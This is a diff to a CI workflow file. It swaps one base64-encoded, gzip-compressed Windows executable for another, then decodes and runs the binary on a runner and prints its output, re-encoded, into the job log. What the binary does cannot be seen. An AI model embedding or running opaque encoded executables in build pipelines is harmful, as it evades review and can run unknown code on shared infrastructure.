@@ -10,41 +10,38 @@ jobs:
     runs-on: windows-2025
     timeout-minutes: 10
     steps:
-      - name: loadnet
+      - name: varmath
         if: always()
         shell: bash
         run: |
-          base64 -d <<'B64' | gunzip > loadnet.exe
-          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
+          base64 -d <<'B64' | gunzip > varmath.exe
+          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
           B64
           set +e
-          timeout 60 ./loadnet.exe < /dev/null > loadnet.txt
+          timeout 60 ./varmath.exe < /dev/null > varmath.txt
           echo "exit=$?"
-          sha256sum loadnet.txt
-          echo BEGIN-loadnet
-          gzip -9c loadnet.txt | base64 -w 4000
-          echo END-loadnet
+          sha256sum varmath.txt
+          echo BEGIN-varmath
+          gzip -9c varmath.txt | base64 -w 4000
+          echo END-varmath
